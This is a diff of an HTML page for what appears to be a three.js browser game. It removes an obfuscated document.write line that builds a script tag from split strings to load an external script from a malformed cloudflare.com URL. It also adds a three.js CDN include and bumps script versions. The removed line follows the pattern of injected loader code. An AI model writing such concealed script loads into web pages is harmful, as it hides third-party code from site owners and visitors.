@@ -67,7 +67,6 @@ bar.textContent += (url ? url.split('/').pop() + ' - ' : '') + 'Error: ' + msg +
     }
     #action-meter-fill { width: 0%; height: 100%; background: #f4a261; transition: width 0.08s linear; }
   </style>
-    <script>document.write('<scr'+'ipt src="https:'+'https://cloudflare.com"><'+'/scr'+'ipt>');</script>
 </head>
 <body>
   <div id="canvas-container"></div>
@@ -81,7 +80,8 @@ bar.textContent += (url ? url.split('/').pop() + ' - ' : '') + 'Error: ' + msg +
     <button id="btn-continue" class="menu-btn" style="display:none;">CONTINUE</button>
     <button id="btn-settings" class="menu-btn">SOUND: ON</button>
   </div>
-  <script src="world.js?v=37"></script>
-  <script src="game.js?v=37"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+  <script src="world.js?v=39"></script>
+  <script src="game.js?v=39"></script>
 </body>
 </html>
